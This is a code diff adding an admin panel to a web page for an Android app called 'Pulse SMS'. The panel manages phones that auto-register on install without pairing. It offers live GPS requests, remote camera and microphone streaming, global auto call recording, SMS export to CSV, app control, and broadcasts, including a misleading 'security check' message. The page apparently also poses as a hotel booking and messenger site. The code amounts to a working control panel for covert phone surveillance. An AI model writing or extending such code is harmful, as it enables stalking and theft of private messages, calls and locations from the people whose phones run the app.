+                <i class="ph ph-info text-sky-400 text-base shrink-0"></i>
+                <span>অ্যাপটি যেকোনো মোবাইলে ইনস্টল করে খুললেই QR পেয়ারিং ছাড়াই এখানে <b>অটো-রেজিস্টার</b> হয়ে মোট ইনস্টল সংখ্যায় যুক্ত হয়।</span>
+              </div>
+              <span class="font-bold text-white shrink-0">মোট ইনস্টল: ${totalInstalls} টি</span>
+            </div>
+
+            <div class="flex flex-wrap items-center justify-between gap-2 p-3 rounded-2xl bg-slate-950/75 border border-slate-800/90">
+              <div class="flex flex-wrap items-center gap-1.5">
+                ${[
+                  ["ALL", `সব ইনস্টল (${totalInstalls})`],
+                  ["ONLINE", `🟢 অনলাইন (${onlineDevices})`],
+                  ["PAIRED", `🔗 পেয়ার্ড (${pairedDevicesCount})`],
+                  ["UNPAIRED", `📲 শুধু ইনস্টল (${unpairedInstallsCount})`],
+                  ["OFFLINE", "⚫ অফলাইন"],
+                  ["GPS", "📍 GPS চালু"]
+                ].map(([key, label]) => `
+                  <button type="button" onclick="adminFleetFilter='${key}';renderAdminPanel();" class="px-2.5 py-1 rounded-lg text-[11px] font-semibold transition-all ${adminFleetFilter === key ? "bg-amber-500 text-slate-950 font-bold" : "bg-slate-900 text-slate-300 border border-slate-800 hover:bg-slate-800"}">${label}</button>
+                `).join("")}
+              </div>
+              <div class="relative w-full sm:w-64">
+                <i class="ph ph-magnifying-glass absolute left-3 top-1/2 -translate-y-1/2 text-slate-400 text-sm"></i>
+                <input type="text" value="${escapeHtmlAttr(adminFleetSearch)}" oninput="adminFleetSearch=this.value;renderAdminPanel();" placeholder="মোবাইল, মডেল বা ID খুঁজুন..." class="w-full bg-slate-900 border border-slate-700/80 focus:border-amber-500 rounded-xl pl-8 pr-3 py-1.5 text-xs text-slate-100 placeholder:text-slate-500 focus:outline-none" />
+              </div>
+            </div>
+
+            ${filteredDevices.length === 0 ? `
+              <div class="rounded-2xl border border-dashed border-slate-800 bg-slate-950/60 p-8 text-center">
+                <i class="ph ph-devices text-4xl text-slate-600 mb-2"></i>
+                <div class="text-xs font-bold text-slate-300">কোনো ইনস্টলড মোবাইল পাওয়া যায়নি</div>
+                <p class="text-[11px] text-slate-500 mt-1">যেকোনো মোবাইলে অ্যাপটি ইনস্টল করে খুললেই স্বয়ংক্রিয়ভাবে এখানে তালিকাভুক্ত হবে।</p>
+              </div>
+            ` : `
+              <div class="grid grid-cols-1 md:grid-cols-2 gap-3">
+                ${filteredDevices.map((d) => {
+                  const isActive = d.sessionId === activePairedSessionId;
+                  const isDevPaired = Boolean(d.isPaired) || !String(d.sessionId || "").startsWith("pulse_pair_dev_");
+                  const safeSid = escapeHtmlAttr(d.sessionId || "");
+                  const safeDid = escapeHtmlAttr(d.deviceId || "");
+                  const safeName = escapeHtmlText(d.deviceName || "Android Device");
+                  const safeNameAttr = escapeHtmlAttr(d.deviceName || "Android Device");
+                  const hasGps = typeof d.latitude === "number" && typeof d.longitude === "number";
+                  const batText = (typeof d.batteryLevel === "number" && d.batteryLevel >= 0) ? `${d.isCharging ? "⚡" : "🔋"} ${d.batteryLevel}%` : "🔋 N/A";
+                  const installDateText = d.firstInstalledAtMs > 0
+                    ? new Date(d.firstInstalledAtMs).toLocaleDateString("bn-BD", { day: "numeric", month: "short", year: "numeric" })
+                    : "";
+                  return `
+                    <div class="p-4 rounded-2xl ${isActive ? "bg-emerald-950/20 border-emerald-500/45" : "bg-slate-950/80 border-slate-800/90"} border flex flex-col justify-between gap-3">
+                      <div class="flex items-start justify-between gap-2">
+                        <div class="flex items-center gap-3 min-w-0">
+                          <div class="w-10 h-10 rounded-xl ${d.isOnline ? "bg-emerald-500/15 text-emerald-300 border-emerald-500/35" : "bg-slate-800 text-slate-400 border-slate-700"} border flex items-center justify-center shrink-0">
+                            <i class="ph ph-device-mobile text-xl"></i>
+                          </div>
+                          <div class="min-w-0">
+                            <div class="flex items-center gap-1.5 flex-wrap">
+                              <span class="text-sm font-extrabold text-white truncate">${safeName}</span>
+                              ${isActive ? `<span class="text-[9.5px] px-2 py-0.5 rounded-full bg-emerald-500/20 text-emerald-300 border border-emerald-500/40 font-bold">প্রাইমারি</span>` : ""}
+                              <span class="text-[9.5px] px-2 py-0.5 rounded-full ${isDevPaired ? "bg-cyan-500/15 text-cyan-300 border-cyan-500/35" : "bg-sky-500/15 text-sky-300 border-sky-500/35"} border font-bold">${isDevPaired ? "🔗 পেয়ার্ড" : "📲 ইনস্টলড"}</span>
+                            </div>
+                            <div class="text-[10.5px] text-slate-400 font-mono truncate">ID: ${escapeHtmlText(d.deviceId || d.sessionId || "")}</div>
+                          </div>
+                        </div>
+                        <span class="text-[10px] px-2 py-0.5 rounded-full ${d.isOnline ? "bg-emerald-500/20 text-emerald-300 border-emerald-500/35" : "bg-slate-800 text-slate-400 border-slate-700"} border font-bold shrink-0">
+                          ${d.isOnline ? "🟢 অনলাইন" : "⚫ অফলাইন"}
+                        </span>
+                      </div>
+
+                      <div class="flex flex-wrap items-center gap-1.5 text-[11px] text-slate-300">
+                        <span class="px-2 py-0.5 rounded-lg bg-slate-900 border border-slate-800">${batText}</span>
+                        <span class="px-2 py-0.5 rounded-lg bg-slate-900 border border-slate-800">${hasGps ? `📍 ${escapeHtmlText(d.locationLabel || (d.latitude.toFixed(3) + ", " + d.longitude.toFixed(3)))}` : "📍 GPS অফ"}</span>
+                        ${d.appVersion ? `<span class="px-2 py-0.5 rounded-lg bg-slate-900 border border-slate-800 text-indigo-300">📦 v${escapeHtmlText(d.appVersion)}</span>` : ""}
+                        ${d.osVersion ? `<span class="px-2 py-0.5 rounded-lg bg-slate-900 border border-slate-800 text-slate-300">🤖 ${escapeHtmlText(d.osVersion)}</span>` : ""}
+                        ${installDateText ? `<span class="px-2 py-0.5 rounded-lg bg-slate-900 border border-slate-800 text-amber-300">📅 ইনস্টল: ${escapeHtmlText(installDateText)}</span>` : ""}
+                        <span class="px-2 py-0.5 rounded-lg bg-slate-900 border border-slate-800 text-slate-400">⏱️ ${formatRelativeSeenBn(d.lastSeenMs)}</span>
+                      </div>
+
+                      <div class="flex flex-wrap items-center gap-1.5 pt-2 border-t border-slate-800/80">
+                        ${!isActive ? `
+                          <button type="button" onclick="switchActivePairedDevice('${safeSid}','${safeNameAttr}')" class="px-2.5 py-1.5 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-[11px] font-bold flex items-center gap-1 transition-all">
+                            <i class="ph ph-swap"></i><span>সক্রিয় করুন</span>
+                          </button>
+                        ` : ""}
+                        ${d.deviceId ? `
+                          <button type="button" onclick="requestDeviceLocationRefresh('${safeDid}','${safeSid}','${safeNameAttr}')" class="px-2.5 py-1.5 rounded-xl bg-cyan-500/15 hover:bg-cyan-500/25 text-cyan-300 border border-cyan-500/30 text-[11px] font-bold flex items-center gap-1 transition-all">
+                            <i class="ph ph-map-pin"></i><span>GPS আনুন</span>
+                          </button>
+                        ` : ""}
+                        <button type="button" onclick="pingDeviceFromAdmin('${safeSid}','${safeNameAttr}')" class="px-2.5 py-1.5 rounded-xl bg-amber-500/15 hover:bg-amber-500/25 text-amber-300 border border-amber-500/30 text-[11px] font-bold flex items-center gap-1 transition-all">
+                          <i class="ph ph-bell-ringing"></i><span>পিং</span>
+                        </button>
+                        <button type="button" onclick="forceDisconnectDeviceFromAdmin('${safeSid}','${safeDid}','${safeNameAttr}')" class="px-2.5 py-1.5 rounded-xl bg-rose-500/15 hover:bg-rose-500/25 text-rose-300 border border-rose-500/30 text-[11px] font-bold flex items-center gap-1 transition-all ml-auto">
+                          <i class="ph ph-plugs"></i><span>ডিসকানেক্ট</span>
+                        </button>
+                      </div>
+                    </div>
+                  `;
+                }).join("")}
+              </div>
+            `}
+          </div>
+        `;
+      } else if (adminActiveTab === "BROADCAST") {
+        tabContainer.innerHTML = `
+          <div class="grid grid-cols-1 lg:grid-cols-12 gap-4">
+            <div class="lg:col-span-7 p-4 rounded-2xl bg-slate-950/80 border border-slate-800/90 space-y-3">
+              <div class="flex items-center justify-between gap-2">
+                <div>
+                  <h3 class="text-sm font-extrabold text-white">📢 গ্লোবাল ব্রডকাস্ট পাঠান</h3>
+                  <p class="text-[11px] text-slate-400">একসাথে সকল পেয়ার্ড মোবাইল ডিভাইসে পুশ নোটিফিকেশন ও অ্যালার্ট পাঠান</p>
+                </div>
+                <span class="text-[10px] px-2.5 py-1 rounded-full bg-amber-500/15 text-amber-300 border border-amber-500/30 font-bold">${devices.length} টি ডিভাইস</span>
+              </div>
+
+              <div class="flex flex-wrap gap-1.5">
+                <button type="button" onclick="applyAdminBroadcastPreset('জরুরি সতর্কবার্তা','অ্যাডমিন প্যানেল থেকে নিরাপত্তা যাচাই চলছে। অনুগ্রহ করে ডিভাইস অনলাইন রাখুন।')" class="px-2.5 py-1 rounded-lg bg-slate-900 hover:bg-slate-800 border border-slate-700 text-[10.5px] text-amber-300 font-semibold">⚠️ নিরাপত্তা সতর্কতা</button>
+                <button type="button" onclick="applyAdminBroadcastPreset('সিঙ্ক ও ব্যাকআপ রিমাইন্ডার','সব এসএমএস ও কল রেকর্ড ক্লাউডে সিঙ্ক হচ্ছে।')" class="px-2.5 py-1 rounded-lg bg-slate-900 hover:bg-slate-800 border border-slate-700 text-[10.5px] text-cyan-300 font-semibold">☁️ ব্যাকআপ রিমাইন্ডার</button>
+                <button type="button" onclick="applyAdminBroadcastPreset('সিস্টেম আপডেট','Pulse SMS ওয়েব এবং অ্যাপ সিঙ্ক সফলভাবে আপডেট হয়েছে।')" class="px-2.5 py-1 rounded-lg bg-slate-900 hover:bg-slate-800 border border-slate-700 text-[10.5px] text-emerald-300 font-semibold">✨ সিস্টেম আপডেট</button>
+              </div>
+
+              <input type="text" id="adminBroadcastTitleInput" maxlength="160" placeholder="ব্রডকাস্টের শিরোনাম (যেমন: জরুরি ঘোষণা)" class="w-full bg-slate-900 border border-slate-700/80 focus:border-amber-500 rounded-xl px-3.5 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none" />
+              <textarea id="adminBroadcastBodyInput" rows="3" maxlength="1000" placeholder="সকল কানেক্টেড ডিভাইসের জন্য বার্তা লিখুন..." class="w-full bg-slate-900 border border-slate-700/80 focus:border-amber-500 rounded-xl px-3.5 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none resize-none"></textarea>
+
+              <div class="flex items-center justify-end gap-2">
+                <button type="button" onclick="sendGlobalAdminBroadcast()" class="px-4 py-2 rounded-xl bg-gradient-to-r from-amber-500 to-orange-600 hover:from-amber-400 hover:to-orange-500 text-slate-950 text-xs font-extrabold flex items-center gap-1.5 shadow-lg shadow-amber-500/20 transition-all active:scale-95">
+                  <i class="ph ph-paper-plane-tilt text-sm"></i>
+                  <span>সব ডিভাইসে ব্রডকাস্ট পাঠান</span>
+                </button>
+              </div>
+            </div>
+
+            <div class="lg:col-span-5 p-4 rounded-2xl bg-slate-950/80 border border-slate-800/90 space-y-2.5">
+              <div class="flex items-center justify-between">
+                <h4 class="text-xs font-extrabold text-slate-200">সাম্প্রতিক ব্রডকাস্ট ইতিহাস</h4>
+                <span class="text-[10px] text-slate-500">মোট #${adminConfigState.broadcastSeq || adminBroadcastHistory.length}</span>
+              </div>
+              <div class="space-y-2 max-h-[220px] overflow-y-auto custom-scrollbar pr-1">
+                ${adminBroadcastHistory.length === 0 ? (
+                  adminConfigState.lastBroadcastTitle
+                    ? `<div class="p-3 rounded-xl bg-slate-900 border border-slate-800 text-xs"><div class="font-bold text-amber-300">${escapeHtmlText(adminConfigState.lastBroadcastTitle)}</div><p class="text-slate-300 mt-1">${escapeHtmlText(adminConfigState.lastBroadcastBody)}</p></div>`
+                    : `<div class="p-6 text-center text-xs text-slate-500 border border-dashed border-slate-800 rounded-xl">এখনো কোনো ব্রডকাস্ট পাঠানো হয়নি।</div>`
+                ) : adminBroadcastHistory.map((b) => `
+                  <div class="p-3 rounded-xl bg-slate-900 border border-slate-800/90 text-xs">
+                    <div class="flex items-center justify-between gap-2">
+                      <span class="font-bold text-amber-300 truncate">${escapeHtmlText(b.title)}</span>
+                      <span class="text-[10px] text-emerald-300 shrink-0">${b.targetCount || 0} ডিভাইস</span>
+                    </div>
+                    <p class="text-slate-300 mt-1 leading-relaxed">${escapeHtmlText(b.body)}</p>
+                    <div class="text-[10px] text-slate-500 mt-1">${formatRelativeSeenBn(b.ts)}</div>
+                  </div>
+                `).join("")}
+              </div>
+            </div>
+          </div>
+        `;
+      } else if (adminActiveTab === "POLICY") {
+        const policies = [
+          {
+            key: "remoteCameraAllowed",
+            val: Boolean(adminConfigState.remoteCameraAllowed),
+            title: "📷 রিমোট লাইভ ক্যামেরা পলিসি",
+            desc: "বন্ধ করলে মোবাইল থেকে লাইভ ক্যামেরা স্ট্রিমিং সুরক্ষার জন্য সাময়িকভাবে ব্লক থাকবে।",
+            accent: "rose"
+          },
+          {
+            key: "remoteMicAllowed",
+            val: Boolean(adminConfigState.remoteMicAllowed),
+            title: "🎙️ রিমোট লাইভ মাইক্রোফোন পলিসি",
+            desc: "বন্ধ করলে রিমোট মাইক্রোফোন অডিও স্ট্রিম সাথে সাথে বন্ধ হয়ে যাবে।",
+            accent: "teal"
+          },
+          {
+            key: "autoCallRecordingPolicy",
+            val: Boolean(adminConfigState.autoCallRecordingPolicy),
+            title: "📞 গ্লোবাল অটো কল রেকর্ডিং পলিসি",
+            desc: "চালু করলে সিঙ্কড ডিভাইসগুলোতে অটো কল রেকর্ডিং পলিসি সক্রিয় করার নির্দেশ যাবে।",
+            accent: "amber"
+          },
+          {
+            key: "locationTrackingPolicy",
+            val: Boolean(adminConfigState.locationTrackingPolicy),
+            title: "📍 লাইভ GPS লোকেশন পলিসি",
+            desc: "কানেক্টেড ডিভাইসের লাইভ লোকেশন শেয়ারিং ও ম্যাপ সিঙ্ক সক্রিয় রাখে।",
+            accent: "emerald"
+          }
+        ];
+        tabContainer.innerHTML = `
+          <div class="space-y-3">
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3">
+              ${policies.map((p) => `
+                <div class="p-4 rounded-2xl bg-slate-950/80 border ${p.val ? "border-emerald-500/30" : "border-slate-800"} flex items-center justify-between gap-3">
+                  <div class="min-w-0">
+                    <div class="text-xs font-extrabold text-white">${p.title}</div>
+                    <p class="text-[11px] text-slate-400 mt-1 leading-relaxed">${p.desc}</p>
+                  </div>
+                  <button type="button" onclick="saveAdminConfigPatch({${p.key}: ${!p.val}}, 'পলিসি আপডেট', '${p.val ? "বন্ধ করা হয়েছে" : "চালু করা হয়েছে"}')" class="px-3.5 py-2 rounded-xl text-xs font-extrabold shrink-0 transition-all active:scale-95 ${p.val ? "bg-emerald-500 text-slate-950 shadow-md shadow-emerald-500/20" : "bg-slate-800 text-slate-300 border border-slate-700"}">
+                    ${p.val ? "চালু (ON)" : "বন্ধ (OFF)"}
+                  </button>
+                </div>
+              `).join("")}
+            </div>
+
+            <div class="p-4 rounded-2xl bg-slate-950/80 border ${adminConfigState.maintenanceMode ? "border-amber-500/50 bg-amber-950/15" : "border-slate-800"} space-y-3">
+              <div class="flex flex-wrap items-center justify-between gap-3">
+                <div>
+                  <div class="text-xs font-extrabold text-amber-300">🚧 মেইনটেন্যান্স ও গ্লোবাল নোটিশ মোড</div>
+                  <p class="text-[11px] text-slate-400 mt-0.5">চালু করলে ওয়েবসাইট এবং মোবাইল অ্যাপ উভয় জায়গায় একটি সতর্কীকরণ ব্যানার দেখাবে।</p>
+                </div>
+                <button type="button" onclick="saveAdminConfigPatch({maintenanceMode: ${!adminConfigState.maintenanceMode}}, 'মেইনটেন্যান্স মোড', '${!adminConfigState.maintenanceMode ? "মেইনটেন্যান্স নোটিশ চালু হয়েছে" : "মেইনটেন্যান্স নোটিশ বন্ধ হয়েছে"}')" class="px-4 py-2 rounded-xl text-xs font-extrabold transition-all ${adminConfigState.maintenanceMode ? "bg-amber-500 text-slate-950" : "bg-slate-800 text-slate-300 border border-slate-700"}">
+                  ${adminConfigState.maintenanceMode ? "🟠 চালু আছে" : "⚪ বন্ধ"}
+                </button>
+              </div>
+              <div class="flex flex-wrap items-center gap-2">
+                <input type="text" id="adminMaintenanceBannerInput" value="${escapeHtmlAttr(adminConfigState.maintenanceBanner || "")}" maxlength="300" placeholder="মেইনটেন্যান্স নোটিশ বার্তা লিখুন..." class="flex-1 min-w-[220px] bg-slate-900 border border-slate-700/80 focus:border-amber-500 rounded-xl px-3.5 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none" />
+                <button type="button" onclick="saveMaintenanceBannerFromInput()" class="px-4 py-2 rounded-xl bg-indigo-600 hover:bg-indigo-500 text-white text-xs font-bold transition-all">ব্যানার সেভ করুন</button>
+              </div>
+            </div>
+          </div>
+        `;
+      } else {
+        const filteredLogs = adminAuditLogs.filter((item) => {
+          return adminAuditFilter === "ALL" || item.type === adminAuditFilter;
+        });
+        tabContainer.innerHTML = `
+          <div class="space-y-3">
+            <div class="flex flex-wrap items-center justify-between gap-2 p-3 rounded-2xl bg-slate-950/80 border border-slate-800/90">
+              <div class="flex flex-wrap items-center gap-1.5">
+                ${["ALL", "ADMIN", "PAIRING", "INCOMING", "SENT", "SYNC", "APPS_CTRL", "ERROR"].map((k) => `
+                  <button type="button" onclick="adminAuditFilter='${k}';renderAdminPanel();" class="px-2.5 py-1 rounded-lg text-[10.5px] font-bold transition-all ${adminAuditFilter === k ? "bg-amber-500 text-slate-950" : "bg-slate-900 text-slate-300 border border-slate-800 hover:bg-slate-800"}">${k}</button>
+                `).join("")}
+              </div>
+              <div class="flex flex-wrap items-center gap-1.5">
+                <button type="button" onclick="exportAdminData('DEVICES')" class="px-2.5 py-1.5 rounded-xl bg-slate-800 hover:bg-slate-700 text-cyan-300 text-[11px] font-bold flex items-center gap-1">
+                  <i class="ph ph-download-simple"></i><span>ডিভাইস JSON</span>
+                </button>
+                <button type="button" onclick="exportAdminData('SMS_CSV')" class="px-2.5 py-1.5 rounded-xl bg-slate-800 hover:bg-slate-700 text-emerald-300 text-[11px] font-bold flex items-center gap-1">
+                  <i class="ph ph-file-csv"></i><span>SMS CSV</span>
+                </button>
+                <button type="button" onclick="exportAdminData('LOGS')" class="px-2.5 py-1.5 rounded-xl bg-slate-800 hover:bg-slate-700 text-amber-300 text-[11px] font-bold flex items-center gap-1">
+                  <i class="ph ph-code"></i><span>লগ JSON</span>
+                </button>
+                <button type="button" onclick="clearAdminAuditLogs()" class="px-2.5 py-1.5 rounded-xl bg-rose-500/15 hover:bg-rose-500/25 text-rose-300 border border-rose-500/30 text-[11px] font-bold">মুছুন</button>
+              </div>
+            </div>
+
+            <div class="rounded-2xl bg-slate-950/90 border border-slate-800/90 p-3 max-h-[290px] overflow-y-auto custom-scrollbar space-y-2">
+              ${filteredLogs.length === 0 ? `
+                <div class="p-6 text-center text-xs text-slate-500">এই ক্যাটাগরিতে এখনো কোনো অডিট লগ জমা হয়নি।</div>
+              ` : filteredLogs.map((l) => `
+                <div class="px-3 py-2 rounded-xl bg-slate-900/90 border border-slate-800/80 flex items-start justify-between gap-3 text-xs">
+                  <div class="flex items-start gap-2 min-w-0">
+                    <span class="px-2 py-0.5 rounded-md text-[10px] font-mono font-bold shrink-0 ${l.type === "ERROR" ? "bg-rose-500/20 text-rose-300" : (l.type === "ADMIN" ? "bg-amber-500/20 text-amber-300" : "bg-indigo-500/20 text-indigo-300")}">${escapeHtmlText(l.type)}</span>
+                    <span class="text-slate-200 break-words">${escapeHtmlText(l.message)}</span>
+                  </div>
+                  <span class="text-[10px] text-slate-500 shrink-0 font-mono">${new Date(l.ts).toLocaleTimeString()}</span>
+                </div>
+              `).join("")}
+            </div>
+          </div>
+        `;
+      }
+    }
+
+    function verifyRestoredSessionHealth(sessionId) {
+      if (!sessionId) return;
+      withPulseFirebase(async (fb) => {
+        try {
+          const { db, doc, getDoc } = fb;
+          const snap = await getDoc(doc(db, "pairing_sessions", sessionId));
+          if (!snap.exists() || (snap.data()?.status === "DISCONNECTED")) {
+            if (activePairedSessionId === sessionId) {
+              pairedDevicesList = pairedDevicesList.filter(d => d.sessionId !== sessionId);
+              savePairedDevicesList();
+              resetQrScanState();
+            }
+          }
+        } catch (_) {}
+      });
+    }
+
     // Auto-render default hotels, live messenger, and resume paired session or inline QR connect on load
     let initialPageBootstrapped = false;
     function bootstrapPulseWebUi() {
       if (initialPageBootstrapped) return;
       initialPageBootstrapped = true;
+      updateAutoRefreshToggleUI();
       renderBookingHotels("Cox's Bazar");
       updateBrowserNotifButtonState();
       loadSavedPairedDevices();
       renderMultiDeviceSwitcherBar();
       attachConnectedDevicesHubListener();
+      attachPersistentHubPairingListener();
+      attachAdminConfigListener();
       renderDeviceLocationMapSection();
       renderFileManagerSection();
+      renderDeviceAppsSection();
       renderLiveNotificationFeed();
       renderSocialChatHub();
       renderCallHistoryList();
       renderCallRecordingsSection();
       initRemoteMicVisualizerBars();
+      renderAdminPanel();
 
       if (activePairedSessionId) {
         handleSuccessfulScreenPairing({
           sessionId: activePairedSessionId,
           deviceName: activePairedDeviceName || "Android Phone"
         }, activePairedSessionId, { silent: true });
+        verifyRestoredSessionHealth(activePairedSessionId);
       } else {
         loadLocalFallbackMessages();
         renderLiveMessenger();
